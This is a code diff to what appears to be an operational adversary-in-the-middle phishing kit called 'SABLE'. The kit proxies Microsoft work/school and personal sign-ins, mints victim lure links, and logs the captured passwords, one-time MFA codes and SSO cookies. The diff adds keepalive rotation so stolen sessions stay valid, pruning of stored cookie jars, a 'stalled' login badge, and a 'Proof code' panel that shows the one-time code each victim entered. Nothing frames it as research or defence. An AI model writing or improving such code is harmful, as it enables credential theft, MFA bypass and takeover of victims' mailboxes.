@@ -32,6 +32,7 @@ const { sendTelegram } = require('../src/main/notify');
 const Database = require('better-sqlite3');
 const { dataRoot, dataDir, certDir } = require('../src/main/paths');
 const { readyNames } = require('../src/main/session-ready');
+const { isStalled } = require('../src/main/session-state');
 
 const ROOT = path.resolve(__dirname, '..');
 const DATA = dataDir();
@@ -131,25 +132,37 @@ engine.on('cert', (c) => console.log(`${ts()} [cert] installed ${c && c.domain}`
 // SABLE_KEEPALIVE_MS=0 disables it; 1800000 (30 min) is the suggested value.
 const KEEPALIVE_MS = Number(process.env.SABLE_KEEPALIVE_MS || process.env.AITM_KEEPALIVE_MS) || 0;
 const KEEPALIVE_WINDOW_MS = 7 * 24 * 60 * 60 * 1000;
+const KEEPALIVE_TICK_MS = 60 * 1000;
 let keepaliveBusy = false;
+let keepaliveRot = 0;
 
 async function keepWarm() {
   if (keepaliveBusy) return;
   keepaliveBusy = true;
   try {
     const cutoff = Date.now() - KEEPALIVE_WINDOW_MS;
-    const list = withReady(engine.listSessions(500, 0))
-      .filter((s) => s.ready && (s.last_seen || 0) >= cutoff);
-    for (const s of list) {
+    const due = withReady(engine.listSessions(500, 0))
+      .filter((s) => s.ready && (s.last_seen || 0) >= cutoff
+        && (!engine.jarNeedsRefresh || engine.jarNeedsRefresh(s.id)));
+    if (!due.length) return;
+    // Spread the due set across the configured window instead of sweeping it in
+    // one burst. On the 1-vCPU box a 50-session burst pins the process for ~15
+    // min and collides with live replays; one or two walks a minute does not.
+    const span = Math.max(KEEPALIVE_TICK_MS, KEEPALIVE_MS);
+    const take = Math.min(5, Math.max(1, Math.ceil(due.length * KEEPALIVE_TICK_MS / span)));
+    const batch = [];
+    for (let i = 0; i < Math.min(take, due.length); i++) batch.push(due[(keepaliveRot + i) % due.length]);
+    keepaliveRot = (keepaliveRot + batch.length) % Math.max(1, due.length);
+    for (const s of batch) {
       try {
         const r = await engine.refreshSession(s.id);
         console.log(`${ts()} [keepalive] ${s.id} -> ${r.status}`);
       } catch (e) {
-        console.log(`${ts()} [keepalive] ${s.id} failed: ${e.message}`);
+        console.log(`${ts()} [keepalive] ${s.id} failed: ${e.message} (${e.keepaliveUrl || 'no-url'})`);
       }
       await new Promise((r) => setTimeout(r, 1500));
     }
-    if (list.length) console.log(`${ts()} [keepalive] refreshed ${list.length} session(s)`);
+    console.log(`${ts()} [keepalive] walked ${batch.length}/${due.length} due`);
   } finally {
     keepaliveBusy = false;
   }
@@ -159,7 +172,25 @@ function startKeepalive() {
   if (!KEEPALIVE_MS) return;
   console.log(`${ts()} [boot] keepalive every ${Math.round(KEEPALIVE_MS / 1000)}s`);
   setTimeout(keepWarm, 20000).unref();
-  setInterval(keepWarm, KEEPALIVE_MS).unref();
+  setInterval(keepWarm, Math.min(KEEPALIVE_MS, KEEPALIVE_TICK_MS)).unref();
+}
+
+// Snapshot retention. Every relayed response writes the whole jar, so without a
+// prune the store grows without bound (it was 372 MB of a 390 MB DB). Runs once
+// at boot and then daily; the newest jar per session is always kept.
+function pruneSnapshots() {
+  try {
+    const n = engine.db && engine.db.pruneSnapshots
+      ? engine.db.pruneSnapshots(Number(process.env.SABLE_SNAPSHOT_DAYS || process.env.AITM_SNAPSHOT_DAYS) || 3)
+      : 0;
+    if (n) console.log(`${ts()} [prune] dropped ${n} old snapshot(s)`);
+  } catch (err) {
+    console.log(`${ts()} [prune] failed: ${err.message}`);
+  }
+}
+function startPrune() {
+  setTimeout(pruneSnapshots, 15000).unref();
+  setInterval(pruneSnapshots, 24 * 3600 * 1000).unref();
 }
 
 // ---------------------------------------------------------------- admin UI
@@ -170,18 +201,32 @@ const claims = new Map();
 // A session is READY for replay when its latest cookie jar actually carries the
 // SSO cookies that grant mailbox access. `readyNames` (shared with the engine's
 // burn/drain reporter) is per-target so Yahoo/Google aren't judged by ESTSAUTH.
+// Readiness verdict per session, keyed on the snapshot head so a new capture
+// invalidates it. The verdict query reads the whole latest jar (~months of
+// keepalive walks left 25k snapshots / 372 MB here); the list view polls every
+// few seconds, so the steady state must not touch a jar at all.
+const readyMemo = new Map();
 function sessionReady(id, phishlet) {
   const names = readyNames(phishlet);
   const db = sideDb();
   if (db) {
-    // `instr` in SQLite beats JSON.parse for the list view (500 sessions x tens
-    // of KB): no allocation. Exact `"name":"X"` so A1 does not match A1S.
+    // `instr` in SQLite beats JSON.parse for the list view: no allocation.
+    // Exact `"name":"X"` so A1 does not match A1S.
     try {
-      const sql = 'select (' + names.map(() => 'instr(cookies_json, ?) > 0').join(' or ') + ') as hit from snapshots where session_id = ? order by at desc limit 1';
-      const args = names.map((n) => '"name":"' + n + '"');
-      args.push(id);
-      const row = rq(sql).get.apply(null, args);
-      return !!row && !!row.hit;
+      const head = rq('select count(*) n, max(at) at from snapshots where session_id = ?').get(id) || { n: 0, at: 0 };
+      const memo = readyMemo.get(id);
+      if (memo && memo.n === head.n && memo.at === head.at) return memo.ready;
+      let ready = false;
+      if (head.n) {
+        const sql = 'select (' + names.map(() => 'instr(cookies_json, ?) > 0').join(' or ') + ') as hit from snapshots where session_id = ? order by at desc limit 1';
+        const args = names.map((n) => '"name":"' + n + '"');
+        args.push(id);
+        const row = rq(sql).get(...args);
+        ready = !!row && !!row.hit;
+      }
+      if (readyMemo.size > 5000) readyMemo.clear();
+      readyMemo.set(id, { n: head.n, at: head.at, ready });
+      return ready;
     } catch (e) { /* fall through */ }
   }
   try {
@@ -221,6 +266,7 @@ function esc(s) {
 }
 
 function sessionView(s, cred) {
+  const stalled = isStalled(s);
   return {
     id: s.id,
     short: String(s.id).slice(0, 8),
@@ -236,6 +282,7 @@ function sessionView(s, cred) {
     cookie_count: s.cookie_count || 0,
     hasCreds: !!s.hasCreds,
     ready: !!s.ready,
+    stalled,
     replayed: engine.hasBeenReplayed(s.id),
     parent_id: s.parent_id || '',
     // Victim-side last touch; `last_seen` also moves on keepalive walks.
@@ -307,12 +354,14 @@ function detailFor(id) {
       const cookies = latest ? JSON.parse(latest.cookies_json) : [];
       const creds = {};
       for (const c of captures) if (c.kind === 'credential' && !(c.name in creds)) creds[c.name] = c.value;
+      const codes = captures.filter((c) => c.kind === 'code' && c.value).map((c) => c.value).reverse();
       const pick = (re) => { const e = Object.entries(creds).find(([k]) => re.test(k)); return e ? e[1] : ''; };
       return {
         ...row,
         user: pick(/^(username|email|user|upn|login|loginfmt)$/i),
         pass: pick(/^(password|pass|passwd)$/i),
         credentials: creds,
+        codes,
         sessionArtefacts: captures.filter((c) => c.kind === 'session'),
         warnings: sessionWarnings({ ...row, captures }, cookies),
         indicators: indicatorsFor(row.phishlet),
@@ -338,6 +387,7 @@ function slimSession(d, id) {
     creds_count: d.creds_count, cookie_count: d.cookie_count,
     credentials: d.credentials || {},
     sessionArtefacts: d.sessionArtefacts || [],
+    codes: d.codes || [],
     warnings: d.warnings || [],
     indicators: d.indicators || {},
     latestCookies: d.latestCookies || null,
@@ -783,7 +833,12 @@ body{-webkit-tap-highlight-color:transparent}
   // Why does this row exist? A login (creds), cookies only (silent auth / jar),
   // or plain traffic. Gives the list an explicit answer instead of "unknown row".
   function sessionSource(s) {
-    if (s.hasCreds) return '<span class="badge ok" title="credentials submitted">login</span>';
+    // A captured password is not a login: MSA consumer accounts can still be
+    // sitting on an "account locked" page or the identity-confirm step. Only a
+    // sign-in cookie means the jar actually opens something.
+    if (s.hasCreds && s.ready) return '<span class="badge ok" title="credentials submitted and a sign-in cookie captured">login</span>';
+    if (s.stalled) return '<span class="badge bad" title="credentials captured but the sign-in stalled well past a normal pause - check the request log for the failing hop">stalled</span>';
+    if (s.hasCreds) return '<span class="badge warn" title="credentials captured, but no sign-in cookie yet - a replay would only reach the login page">creds</span>';
     if (s.ready) return '<span class="badge warn" title="cookies landed without a credential submit - typically silent auth">cookies</span>';
     return '<span class="badge dim" title="no login and no sign-in cookie yet">traffic</span>';
   }
@@ -834,7 +889,7 @@ body{-webkit-tap-highlight-color:transparent}
     view: (location.hash || '#/overview').slice(2) || 'overview',
     sessions: [], lures: [], logs: [], certs: [], phishlets: { loaded: [] }, dc: null, status: null, claims: [],
     domains: null, rmZone: '', burn: null, sel: new Set(), expand: new Set(), gateways: [], templates: [],
-    f: { q: '', phishlet: '', ready: false, creds: false, noise: false, sort: 'first_seen' },
+    f: { q: '', phishlet: '', ready: false, creds: false, noise: false, sort: 'last_seen' },
     paused: localStorage.getItem('sable_pause') === '1',
     autoplay: localStorage.getItem('autoplay') === '1',
     viewer: new URLSearchParams(location.search).get('viewer') || localStorage.getItem('sable_viewer') || '',
@@ -1383,6 +1438,7 @@ body{-webkit-tap-highlight-color:transparent}
     var body = '';
     if (S.tab === 'overview') {
       body = '<div class="sec-h">' + ic('key', 13) + 'Logins</div>' + credsBlock(d.credentials) +
+        ((d.codes || []).length ? '<div class="sec-h">' + ic('shield', 13) + 'Proof code</div><span class="badge ok" title="One-time code the victim entered at the confirm step">' + escx(d.codes[0]) + '</span>' : '') +
         '<div class="sec-h">' + ic('layers', 13) + 'Session artefacts</div>' + ((d.sessionArtefacts || []).length ? (d.sessionArtefacts || []).map(function (a) { return '<span class="badge ok">' + escx(a.name) + '</span>'; }).join(' ') : '<span class="dim tiny">none</span>') +
         ((d.warnings || []).length ? '<div class="sec-h">' + ic('shield', 13) + 'Warnings</div>' + (d.warnings || []).map(function (w) { return '<div class="warnline">' + ic('shield', 14) + '<div><b>' + escx(w.title || w.code || w) + '</b>' + (w.detail ? '<div class="tiny">' + escx(w.detail) + '</div>' : '') + '</div></div>'; }).join('') : '') +
         '<div class="sec-h">' + ic('clock', 13) + 'Timeline</div><div class="kv"><span class="k">first seen</span><span class="v">' + clock(d.first_seen) + '</span><span class="k">last activity</span><span class="v">' + clock(d.last_activity || d.first_seen) + '</span></div>';
@@ -1447,7 +1503,8 @@ body{-webkit-tap-highlight-color:transparent}
   function modal(html) { $('#modalBox').innerHTML = html; $('#modal').classList.add('open'); }
   function closeModal() { $('#modal').classList.remove('open'); }
   function mintModal() {
-    var opts = (S.phishlets.loaded || []).map(function (p) { return '<option value="' + escx(p.name) + '"' + (p.name === 'microsoft' ? ' selected' : '') + '>' + escx(p.name) + '</option>'; }).join('');
+    var NAMES = { microsoft: 'Microsoft - work/school', 'microsoft-personal': 'Personal Microsoft' };
+    var opts = (S.phishlets.loaded || []).map(function (p) { return '<option value="' + escx(p.name) + '"' + (p.name === 'microsoft' ? ' selected' : '') + '>' + escx(NAMES[p.name] || p.name) + '</option>'; }).join('');
     modal('<h3>New lure</h3><div class="desc">A victim link for the selected phishlet.</div>' +
       '<div class="field" style="margin-bottom:12px"><label>phishlet</label><select id="mLph">' + opts + '</select></div>' +
       '<div class="field" style="margin-bottom:12px"><label>label</label><input id="mLlabel" value="admin"></div>' +
@@ -1690,12 +1747,15 @@ body{-webkit-tap-highlight-color:transparent}
     render();
   }
   async function tick() {
-    if (S.paused) return;
-    await refreshSessions(); await refreshStatus();
-    if (S.view !== 'live') await refreshBurn();
-    if (S.view === 'sessions' || S.view === 'overview' || S.view === 'burn') { render(); paintAges(); } else renderChrome();
-    if (S.view === 'logs' && $('#logFollow') && $('#logFollow').checked) { await refreshLogs(); repaint(); }
-    if (S.view === 'live') { await refreshClaims(); renderClaims(); }
+    if (S.paused || S.ticking) return;
+    S.ticking = true;
+    try {
+      await refreshSessions(); await refreshStatus();
+      if (S.view !== 'live') await refreshBurn();
+      if (S.view === 'sessions' || S.view === 'overview' || S.view === 'burn') { render(); paintAges(); } else renderChrome();
+      if (S.view === 'logs' && $('#logFollow') && $('#logFollow').checked) { await refreshLogs(); repaint(); }
+      if (S.view === 'live') { await refreshClaims(); renderClaims(); }
+    } finally { S.ticking = false; }
   }
 
   // ---------------------------------------------------------------- cmdk
@@ -2576,6 +2636,7 @@ function startCertRenewal() {
   });
   console.log(`${ts()} [boot] ready - send victims to https://${setup.baseDomain}/?l=...`);
   startKeepalive();
+  startPrune();
 })().catch((err) => {
   console.error(`${ts()} [FATAL] ${err.stack || err.message}`);
   process.exit(1);
